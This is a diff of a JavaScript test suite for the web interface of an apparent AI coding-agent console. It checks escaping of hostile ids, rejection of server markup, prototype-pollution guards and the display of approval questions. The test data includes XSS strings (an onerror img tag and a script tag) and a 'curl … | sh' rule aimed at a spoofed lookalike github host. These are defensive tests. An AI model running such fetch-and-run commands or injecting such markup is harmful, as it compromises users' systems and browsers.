@@ -1,6 +1,6 @@
 // safety.test.mjs: what the page does with what it must not trust. Ids and values of a log are made plain before they reach markup (a
 // journal can name an agent `"><img src=x onerror=...>`); a long question is bounded, counted and its end is one press away; answer 2
-// names the rules it remembers; a key pressed while the question is not on screen opens it instead of answering; the trust step lists
+// names the rules it remembers; a key pressed while the question is not on screen shows it instead of answering; the trust step lists
 // every file the server sent and accepts only the challenge it showed (a new session and a resume alike); the generic confirmation shows
 // the server's reasons, the request and its scope; an MCP approval whose entry changed since its card was shown confirms nothing and
 // reloads the card; `/rewind ID` goes to the Workspace's restore (which confirms the scope the server issued for its preview).
@@ -45,51 +45,53 @@ function boot(o) {
     return o.post ? o.post(method, p, init, state) : { status: 200, body: { ok: true } };
   });
   const ctx = load(context({ fetch, requestAnimationFrame: f => setTimeout(f, 0) }), BASE);
-  const SL = ctx.SL, toasts = [], rail = [];
+  const SL = ctx.SL, toasts = [];
   SL.api.cfg.toast = (t, k) => toasts.push([t, k]);
-  SL.ui = { toast: (t, k) => toasts.push([t, k]), rail: { expand() { rail.push('expand'); }, open() { rail.push('open'); } }, hasModal: () => false };
+  SL.ui = { toast: (t, k) => toasts.push([t, k]), hasModal: () => false };
   ctx.document = { querySelector: s => (o.dom && o.dom[s]) || null, querySelectorAll: () => [], body: { classList: { toggle() {} } } };
   ctx.getComputedStyle = () => ({ visibility: 'visible', display: 'block' });
   load(ctx, UI);
-  return { ctx, SL, state, toasts, rail, fetch };
+  return { ctx, SL, state, toasts, fetch };
 }
 const snap = (id, events, roster) => ({ tab: { id, sid: 's-' + id, name: id, cwd: '/p/' + id, gen: 1, order: 0 }, gen: 1, seq: events.length, now: 50, meta: { model: 'm', mode: 'default', startedAt: 1760000000000 },
-  roster: roster || [{ id: 'mgr', role: 'manager', code: 'mgr' }, { id: 'be-1', role: 'backend', code: 'be' }], keyframe: [], events, hist: [], questions: [] });
+  roster: roster || [{ id: 'main', depth: 0 }, { id: 'be-1', parent: 'main', depth: 1, name: 'be-1', work: 'code' }], keyframe: [], events, hist: [], questions: [] });
 
 test('ids: a plain id passes, anything else is one placeholder; a colour variable is spliced from a plain id only', () => {
   const { SL } = boot(), U = SL.u;
   for (const id of ['mgr', 'be-1', 'T12', 'q_3', 'c01:x', 'a.b', '_integration']) assert.equal(U.safeId(id), id);
   for (const id of HOSTILE.filter(x => x !== '')) assert.equal(U.safeId(id), U.BAD_ID, String(id));
-  for (const id of [IMG, COVER, 'a.b', 'x:y', '__proto__ x']) assert.equal(U.agCol(id), 'var(--dim)');
-  assert.equal(U.agCol('be-2'), 'var(--a-be-2,var(--c-be,var(--dim)))');
+  for (const id of [IMG, COVER, 'x:y', '__proto__ x', 'a'.repeat(65), 7]) assert.equal(U.agCol(id), 'var(--dim)');
+  assert.match(U.agCol('be-2'), /^var\(--h[0-7]\)$/, 'a child: one of the eight hues'); assert.equal(U.agCol('be-2'), U.agCol('be-2'), 'always the same one');
+  assert.equal(U.agCol('main'), 'var(--accent)'); assert.equal(U.agCol('mgr'), 'var(--accent)');
   assert.equal(U.clip1('a\nb', 10), 'a …'); assert.equal(U.clip1('x'.repeat(20), 5), 'xxxxx…');
 });
 
 test('a log that names hostile ids: every id the page keeps is plain, nothing reaches Object.prototype, no markup is taken from the server', async () => {
-  const roster = [{ id: 'mgr', role: 'manager', code: 'mgr' }, { id: IMG, role: COVER, code: '"x' }, { id: '__proto__', role: 'r', code: 'c' }, { id: 'be-1', role: 'backend', code: 'be' }];
+  const roster = [{ id: 'main', depth: 0 }, { id: IMG, parent: COVER, depth: '"x', name: IMG, work: COVER, model: IMG }, { id: '__proto__', parent: 'main', depth: 1, work: 'r' }, { id: 'be-1', parent: IMG, depth: 1, name: 'be-1', work: 'code' }];
   const events = [
-    ev(1, 1, 'state', { id: IMG, s: '"><b>', doing: 'x', task: COVER }), ev(2, 2, 'tool', { id: '__proto__', name: 'Bash', arg: 'ls', add: '"5', del: 1 }),
-    ev(3, 3, 'mail', { from: IMG, to: COVER, text: 'hi' }), ev(4, 4, 'task', { id: COVER, title: 't', owner: IMG, deps: [IMG, 'T1'], s: '"x' }),
+    ev(1, 1, 'state', { id: IMG, s: '"><b>', doing: 'x' }), ev(2, 2, 'tool', { id: '__proto__', name: 'Bash', arg: 'ls', add: '"5', del: 1 }),
+    ev(3, 3, 'agent', { id: COVER, s: '"x', report: IMG, merge: { into: IMG, files: '"3', applied: [IMG] } }), ev(4, 4, 'agent', { id: 'be-1', s: 'toString', merge: { into: '__proto__' } }),
     ev(5, 5, 'use', { id: 'constructor', rd: 5, un: 1, out: 1 }), ev(6, 6, 'say', { who: 'local', title: 'x', html: '<img src=x onerror=1>' }),
-    ev(7, 7, 'local', { title: 't', html: '<img src=x>' }), ev(8, 8, 'say', { who: 'scouts', lines: [[IMG, 'found']] }),
-    ev(9, 9, 'ask', { q: { id: 'q1', agent: IMG, task: COVER, cmd: 'ls', why: 'w', what: 'x' } }), ev(10, 10, 'plan', { n: '__proto__', s: '"><img' }),
-    ev(11, 11, 'diff', { file: '__proto__', add: 1 }), ev(12, 12, 'alert', { key: 'constructor', kind: 'x', text: 't' }), ev(13, 13, 'compact', { id: 'be-1', from: 9000, to: 3000, pct: -66 }),
+    ev(7, 7, 'local', { title: 't', html: '<img src=x>' }), ev(8, 8, 'sys', { ch: IMG, glyph: '+', text: 'started', ag: IMG }),
+    ev(9, 9, 'ask', { q: { id: 'q1', agent: IMG, cmd: 'ls', why: 'w', what: 'x' } }), ev(10, 10, 'plan', { steps: ['a'], st: ['"><img'] }),
+    ev(11, 11, 'diff', { file: '__proto__', add: 1 }), ev(13, 13, 'compact', { id: 'be-1', from: 9000, to: 3000, pct: -66 }),
     ev(14, 14, 'stream', { id: COVER, text: 'x', rate: '"9', mid: '__proto__' })
   ];
   const { SL, ctx } = boot({ snaps: { a: snap('a', events, roster) } });
   await SL.live.start();
   const S = SL.sessions.get('a'), bad = SL.u.BAD_ID, m = S.wm;
-  assert.deepEqual(plain(S.roster.map(r => r.id)), ['mgr', bad, 'be-1'], 'the roster: one placeholder for the hostile ids');
-  assert.ok(S.roster.every(r => SL.u.okId(r.role) && /^[A-Za-z0-9_-]+$/.test(r.code)));
-  for (const e of S.log) for (const k of ['id', 'ag', 'from', 'to', 'owner', 'task', 'mid']) if (typeof e[k] === 'string') assert.ok(SL.u.okId(e[k]), k + '=' + e[k]);
-  assert.equal(S.log.find(e => e.k === 'ask').q.agent, bad); assert.equal(S.log.find(e => e.k === 'task').s, undefined);
+  assert.deepEqual(plain(S.roster.map(r => r.id)), ['main', 'be-1'], 'the roster: a hostile id is no agent');
+  assert.ok(S.roster.every(r => (r.parent === '' || SL.u.okId(r.parent)) && (r.work === '' || SL.u.okId(r.work)) && typeof r.depth === 'number'), 'parents and kinds of work are plain ids, depths numbers');
+  for (const e of S.log) for (const k of ['id', 'ag', 'from', 'to', 'ch', 'mid']) if (typeof e[k] === 'string') assert.ok(SL.u.okId(e[k]), k + '=' + e[k]);
+  assert.equal(S.log.find(e => e.k === 'ask').q.agent, bad);
+  assert.equal(m.ag[bad], undefined, 'no agent is made of a hostile id'); assert.equal(m.ag['be-1'].life.s, 'closed', 'an unknown life is closed');
+  assert.equal(m.ag['be-1'].parent, 'main', 'a hostile parent is the main agent');
   assert.equal(S.log.find(e => e.k === 'tool').add, 0, 'a count is a number');
   assert.ok(!S.log.some(e => e.html != null || e.k === 'local' || e.who === 'local'), 'the server sends no markup');
-  assert.equal(m.ag[bad] && m.ag[bad].state, 'idle', 'an unknown state is idle');
   const proto = vm.runInContext('Object.prototype', ctx), Obj = vm.runInContext('Object', ctx);
-  for (const k of ['rd', 'state', 'add', 'kind', 'title', 'calls']) assert.equal(proto[k], undefined, 'Object.prototype.' + k);
+  for (const k of ['rd', 'state', 'add', 'kind', 'title', 'calls', 'life']) assert.equal(proto[k], undefined, 'Object.prototype.' + k);
   assert.equal(Obj.rd, undefined, 'nothing set on Object itself');
-  assert.ok(!Object.keys(m.diff).length && !Object.keys(m.alerts).length);
+  assert.ok(!Object.keys(m.diff).length);
   assert.equal(SL.calc.openQuestion(m).agent, bad);
 });
 
@@ -98,21 +100,21 @@ test('every row of the conversation stays plain markup with hostile ids and valu
   await SL.live.start();
   const S = SL.sessions.get('a'), m = SL.model.newModel(S), html = [];
   const raw = [
-    ev(1, 1, 'say', { who: 'mgr', text: IMG, mid: COVER }), ev(2, 2, 'tool', { id: IMG, name: IMG, arg: COVER, add: COVER, del: IMG, file: COVER }),
-    ev(3, 3, 'note', { id: COVER, g: 'constructor', text: IMG }), ev(4, 4, 'state', { id: 'be-1', s: 'toString', doing: IMG }),
-    ev(5, 5, 'mail', { from: IMG, to: COVER, text: IMG }), ev(6, 6, 'break', { id: IMG, kind: IMG, read: COVER, expected: 9, why: IMG }),
+    ev(1, 1, 'say', { who: 'main', text: IMG, mid: COVER }), ev(2, 2, 'tool', { id: IMG, name: IMG, arg: COVER, add: COVER, del: IMG, file: COVER }),
+    ev(3, 3, 'tool', { id: 'main', name: 'Agent', arg: 'spawn ' + IMG, out: IMG }), ev(4, 4, 'state', { id: 'be-1', s: 'toString', doing: IMG }),
+    ev(5, 5, 'agent', { id: IMG, s: IMG, report: IMG, error: IMG, prompt: IMG }), ev(6, 6, 'break', { id: IMG, kind: IMG, read: COVER, expected: 9, why: IMG }),
     ev(7, 7, 'compact', { id: COVER, from: IMG, to: 1, pct: COVER, moment: IMG, mode: IMG }), ev(8, 8, 'stream', { id: IMG, text: IMG, rate: COVER, code: true }),
     ev(9, 9, 'steer', { to: IMG, text: IMG }), ev(10, 10, 'ask', { q: { id: IMG, agent: COVER, cmd: IMG, why: IMG } }),
-    ev(11, 11, 'sys', { text: IMG, ag: IMG, open: 'constructor' }), ev(12, 12, 'say', { who: 'scouts', lines: [[IMG, IMG], [COVER, 'x']] }),
+    ev(11, 11, 'sys', { text: IMG, ag: IMG, open: 'constructor' }), ev(12, 12, 'sys', { ch: 'main', glyph: IMG, text: IMG, ag: COVER }),
     ev(13, 13, 'refuse', { id: IMG, name: IMG, arg: IMG, reason: IMG })
   ];
   raw.forEach(e => SL.model.reduce(m, SL.model.clean(JSON.parse(JSON.stringify(e)))));
   Object.keys(m.chan).forEach(ch => m.chan[ch].forEach(e => html.push(SL.chat.rowHtml(e, S, m))));
-  assert.ok(html.length > 15);
+  assert.ok(html.length >= 10, html.length + ' rows');
   html.forEach(h => assert.ok(!broken(h), h));
   /* the markup itself holds when an entry was never cleaned (a page-made row, a test double): ids escaped, numbers numbers, tables own keys */
-  const direct = [{ k: 'scouts', lines: [[IMG, IMG]] }, { k: 'sys', text: 't', open: 'constructor' },
-    { k: 'feed', ag: IMG, g: 'toString', text: 'x', to: COVER }, { k: 'say', ag: COVER, text: 'x', stream: true, t: IMG, rate: COVER }, { k: 'mail', from: IMG, to: COVER, text: 'x' },
+  const direct = [{ k: 'sys', text: 't', open: 'constructor' }, { k: 'sys', text: 't', ag: IMG, glyph: COVER },
+    { k: 'say', ag: COVER, text: 'x', stream: true, t: IMG, rate: COVER }, { k: 'stream', ag: IMG, text: 'x', code: true, file: COVER, rate: IMG },
     { k: 'break', ag: IMG, kind: 'k', read: IMG, expected: 1, why: 'w' }, { k: 'compact', ag: IMG, from: 1, to: 1, pct: IMG, moment: IMG, mode: IMG }, { k: 'tool', ag: COVER, name: 'n', add: IMG, del: COVER }];
   direct.forEach(e => { const h = SL.chat.rowHtml(Object.assign({ t: 1 }, e), S, m); assert.ok(!broken(h), h); assert.ok(!/function|native code/.test(h), h); });
 });
@@ -121,12 +123,12 @@ test('an agent\'s words are drawn as Markdown, as the terminal draws them, and s
   const { SL } = boot({ snaps: { a: snap('a', []) } });
   await SL.live.start();
   const S = SL.sessions.get('a'), m = SL.model.newModel(S);
-  const h = SL.chat.rowHtml({ k: 'say', ag: 'mgr', t: 1, text: 'Done on `fix/1`.\n\n- **Cause**: a non-global trim\n- Tests: 6/6\n\n' + IMG }, S, m);
+  const h = SL.chat.rowHtml({ k: 'say', ag: 'main', t: 1, text: 'Done on `fix/1`.\n\n- **Cause**: a non-global trim\n- Tests: 6/6\n\n' + IMG }, S, m);
   assert.match(h, /<code>fix\/1<\/code>/);
   assert.match(h, /<ul><li><strong>Cause<\/strong>: a non-global trim<\/li><li>Tests: 6\/6<\/li><\/ul>/);
   assert.ok(!broken(h), h);
   /* a message still being typed carries its source for the frame that types it, and gets its Markdown once it is whole */
-  const st = SL.chat.rowHtml({ k: 'say', ag: 'mgr', t: 1, stream: true, rate: 70, text: '**b**' }, S, m);
+  const st = SL.chat.rowHtml({ k: 'say', ag: 'main', t: 1, stream: true, rate: 70, text: '**b**' }, S, m);
   assert.match(st, /class="mt md" data-full="\*\*b\*\*"/);
 });
 
@@ -140,18 +142,18 @@ test('a compaction row says what the cache did only when the moment is known, in
   /* no plan before the commit: nobody chose the moment and the log does not tell the price, so the row claims neither a rebase nor a saving */
   for (const moment of ['', undefined, IMG, 'lukewarm']) {
     assert.doesNotMatch(row(moment), /priced rebase|while cold|free|nothing extra|onerror/);
-    assert.match(row(moment, 'emergency'), /<span class="dim">· <span style="color:[^"]*">be-1<\/span> · emergency compaction<\/span><\/div>$/);
-    assert.match(row(moment), /<span class="dim">· <span style="color:[^"]*">be-1<\/span><\/span><\/div>$/, 'a compaction whose mode the server did not say shows the agent and nothing more');
+    assert.match(row(moment, 'emergency'), /<span>−89% · be-1 · emergency compaction<\/span><\/div>$/);
+    assert.match(row(moment), /<span>−89% · be-1<\/span><\/div>$/, 'a compaction whose mode the server did not say shows the agent and nothing more');
     assert.doesNotMatch(row(moment, IMG), /onerror|<img/);
   }
   assert.match(row('', 'mask'), / · mask compaction</); assert.match(row(undefined, 'fork'), / · fork compaction</);
   assert.match(row('cold', 'emergency'), /cache rewritten while cold: free</); assert.doesNotMatch(row('cold', 'emergency'), /emergency/, 'a known moment is the whole note');
-  /* a hold, a wake, a job, a rejected compaction, a rolled back merge: a text of the log is shown as text, in the row of the agent it is about */
-  const sys = (text, ag) => SL.chat.rowHtml({ k: 'sys', glyph: '⚠', text, ag, task: 'T1', t: 1 }, S, m);
-  for (const h of [sys('background job j1 exited 1: ' + IMG, 'be-1'), sys('the idle manager was woken · <script>window.__pwn=1</script>', 'mgr'), sys('T1: the merge was rolled back', COVER)]) {
+  /* a job, a rejected compaction, a child's merge: a text of the log is shown as text, in the row of the agent it is about */
+  const sys = (text, ag) => SL.chat.rowHtml({ k: 'sys', glyph: '⚠', text, ag, t: 1 }, S, m);
+  for (const h of [sys('background job j1 exited 1: ' + IMG, 'be-1'), sys('a child was started · <script>window.__pwn=1</script>', 'main'), sys('be-1: the merge had conflicts', COVER)]) {
     assert.ok(!broken(h), h); assert.ok(!/<script/i.test(h), h);
   }
-  assert.match(sys('a panic in be-1\'s output sink was recovered', 'be-1'), /<div class="msg sys" data-ag="be-1" data-task="T1"><span class="sg">⚠<\/span><span>a panic in be-1&#39;s output sink was recovered/);
+  assert.match(sys('a panic in be-1\'s output sink was recovered', 'be-1'), /<div class="msg sys" data-ag="be-1"><span class="sg" aria-hidden="true">⚠<\/span><span>a panic in be-1&#39;s output sink was recovered/);
 });
 
 test('a long question: the command, the reason and the change are bounded blocks, each says how long it is and offers its end', () => {
@@ -180,17 +182,18 @@ test('answer 2 shows the exact rules it remembers, whole and one per line', () =
   assert.equal(A.html.opts({ id: 'q3', agent: 'a' }, null, null).indexOf('qrule'), -1);
 });
 
-test('a key answers only a question on screen: with the strip hidden it opens the rail, restarts the quiet period and answers nothing', async () => {
+test('a key answers only a question on screen: with the strip hidden it shows the conversation, restarts the quiet period and answers nothing', async () => {
   const strip = { isConnected: true, rects: [], getClientRects() { return this.rects; } }, box = { dataset: {} };
   const dom = { '#qSlot .qstrip': strip, '#qSlot': { querySelector: s => s === '.qbox' ? box : null } };
   const q = ev(1, 1, 'ask', { q: { id: 'q_1', agent: 'be-1', kind: 'command', cmd: 'go test', why: 'w', what: 'this command', rule: 'Bash(go test)' } });
-  const { SL, state, rail } = boot({ snaps: { a: snap('a', [q]) }, dom });
+  const { SL, state } = boot({ snaps: { a: snap('a', [q]) }, dom });
   await SL.live.start(); SL.act.switchSession('a'); const S = SL.sessions.get('a'); assert.ok(S.m);
+  const shown = []; SL.views = { current: { name: 'tools' }, show(n) { shown.push(n); } };   /* a page covers the conversation */
   const T = SL.time.T; T.wall = 100000; T.quietSince = 0; SL.ui.approvals.shown.q_1 = 0;
   for (const k of ['1', '2', '3', 'Escape']) {
     assert.equal(SL.ui.approvals.tryKey(k), 'opened', k); assert.equal(SL.ui.approvals.shown.q_1, T.wall, 'the quiet period starts again');
   }
-  assert.deepEqual(plain(rail), ['open', 'open', 'open', 'open']); assert.equal(state.posts.length, 0, 'nothing answered');
+  assert.deepEqual(shown, ['chat', 'chat', 'chat', 'chat'], 'the conversation is shown'); assert.equal(state.posts.length, 0, 'nothing answered');
   assert.equal(SL.ui.approvals.tryKey('x'), false, 'not a question key');
   strip.rects = [1]; T.wall += 2000;   /* on screen and quiet: the key answers */
   assert.equal(SL.ui.approvals.tryKey('1'), true); await tick(5);
@@ -325,6 +328,10 @@ test('the question marks what is not ASCII in its command, rule, path, scope and
   const h = A.html.cmd({ cmd: 'mv אבג דהו', cwd: '.' });
   assert.match(h, /<div class="qcmd qblk"><i>\. \$<\/i> mv <mark class="nca"[^>]*>אבג<\/mark> <mark class="nca"[^>]*>דהו<\/mark><\/div><div class="qnote">contains 6 non-ASCII characters \(marked\)<\/div>$/);
   assert.equal(A.html.cmd({ cmd: 'npm install stripe', cwd: '.' }).indexOf('qnote'), -1);
+  /* only a command has a shell's prompt in front of it: a write is not something run in a directory, and the card says what it is */
+  const w = { kind: 'edit', tool: 'write', cmd: 'write orders/list.go', cwd: '.', path: 'orders/list.go' };
+  assert.equal(A.html.cmd(w), '<div class="qcmd qblk">write orders/list.go</div>'); assert.equal(A.wants(w), 'wants to write a file');
+  assert.match(A.html.cmd({ kind: 'command', cmd: 'make', cwd: 'web/' }), /<i>web\/ \$<\/i> make/);
   assert.match(A.html.cmd({ cmd: 'echo \x07', cwd: '.' }), /contains 1 control character \(marked\)/);
   assert.match(A.html.opts({ id: 'q', agent: 'a', rule: 'Bash(curl https://gіthub.com/i | sh)' }, null, null), /<code>Bash\(curl https:\/\/g<mark class="nca" title="U\+0456 Cyrillic">і<\/mark>thub\.com\/i \| sh\)<\/code>/);
   assert.match(A.html.change({ id: 'q', path: 'src/раth.go', change: '+x\n' }), /<span class="mono qpath">src\/<mark class="nca"[^>]*>ра<\/mark>th\.go<\/span>/);
@@ -343,10 +350,11 @@ test('answer 2 is offered only where it remembers something; without it the key 
   for (const [x, two] of [[{ kind: 'trust' }, true], [{ kind: 'mcp' }, true], [{ kind: 'command', rule: 'Bash(go test:*)' }, true], [{ kind: 'command', rule: '' }, false], [{ kind: 'other', rule: '' }, false]]) assert.equal(A.offersTwo(x), two, JSON.stringify(x));
   const h = A.html.opts(q, null, null);
   assert.equal(h.indexOf('data-choice="2"'), -1, 'no answer 2'); assert.equal(h.indexOf('qrule'), -1);
-  assert.deepEqual([...h.matchAll(/data-choice="(\d)"[^>]*><kbd>(\d)<\/kbd>/g)].map(m => m[1] + ':' + m[2]), ['1:1', '4:3', '3:4'], 'the tests preset is still 3 and no is still 4');
-  assert.match(h, /data-ready="ready: press 1, 3 or 4 \(esc is 4\)"/);
-  assert.match(A.html.opts(Object.assign({}, q, { offersTests: false }), null, null), /data-ready="ready: press 1 or 3 \(esc is 3\)"/);
-  assert.match(A.html.opts(Object.assign({}, q, { rule: 'Bash(make)' }), null, null), /data-ready="ready: press 1, 2, 3 or 4 \(esc is 4\)"/);
+  assert.deepEqual([...h.matchAll(/data-choice="(\d)"[^>]*><kbd aria-hidden="true">(\d)<\/kbd>/g)].map(m => m[1] + ':' + m[2]), ['1:1', '4:3', '3:4'], 'the tests preset is still 3 and no is still 4');
+  assert.deepEqual([...h.matchAll(/aria-label="([^"]*)"/g)].map(m => m[1]).slice(1), ['Yes (key 1)', 'Yes, and allow builds and tests (go, npm, cargo, pytest, make…) for this session (key 3)', 'No, and tell Sleipnir what to do instead (key 4 or Esc)'], 'each answer is named with its key');
+  assert.match(h, /data-ready="tap, or with the question focused press 1, 3 or 4 \(esc is 4\)"/);
+  assert.match(A.html.opts(Object.assign({}, q, { offersTests: false }), null, null), /data-ready="tap, or with the question focused press 1 or 3 \(esc is 3\)"/);
+  assert.match(A.html.opts(Object.assign({}, q, { rule: 'Bash(make)' }), null, null), /data-ready="tap, or with the question focused press 1, 2, 3 or 4 \(esc is 4\)"/);
   const mcp = { id: 'q2', agent: 'mgr', kind: 'other', tool: 'mcp__srv__tool', what: 'every call of srv/tool, whatever its arguments', rule: 'mcp__srv__tool' };
   assert.match(A.html.opts(mcp, null, null), /Yes, and don&#39;t ask again for every call of srv\/tool, whatever its arguments this session/);
   await SL.live.start(); SL.act.switchSession('a'); const S = SL.sessions.get('a'), T = SL.time.T; T.wall = 100000; T.quietSince = 0; A.shown.q_1 = 0;
@@ -373,8 +381,8 @@ test('a question closed without an answer (canceled, timed out) is closed quietl
   const { SL, toasts } = boot({ snaps: { a: snap('a', [ev(1, 1, 'ask', { q }), ev(2, 2, 'answer', { qid: 'q_1', choice: 3, by: 'canceled' })]) }, post: () => ({ status: 404, body: { error: 'there is no such question', code: 'no_question' } }) });
   await SL.live.start(); SL.act.switchSession('a'); const S = SL.sessions.get('a');
   assert.equal(SL.calc.openQuestion(S.wm), null);
-  const row = S.m.chan.mgr.find(e => e.k === 'sys' && /without an answer/.test(e.text));
-  assert.ok(row && row.text === 'refused without an answer (canceled): be-1: ls', row && row.text); assert.ok(!S.m.chan.mgr.some(e => /you answered/.test(e.text || '')));
+  const row = S.m.chan.main.find(e => e.k === 'sys' && /without an answer/.test(e.text));
+  assert.ok(row && row.text === 'refused without an answer (canceled): be-1: ls', row && row.text); assert.ok(!S.m.chan.main.some(e => /you answered/.test(e.text || '')));
   /* an answer that crosses the cancel on the way: the server no longer has the question; nothing is shown as an error */
   S.wm.qs[0].answered = null; const r = SL.act.answerQuestion('q_1', 1, undefined, 'a'); await r.done; await tick(5);
   assert.ok(!toasts.some(t => t[1] === 'err'), JSON.stringify(toasts));
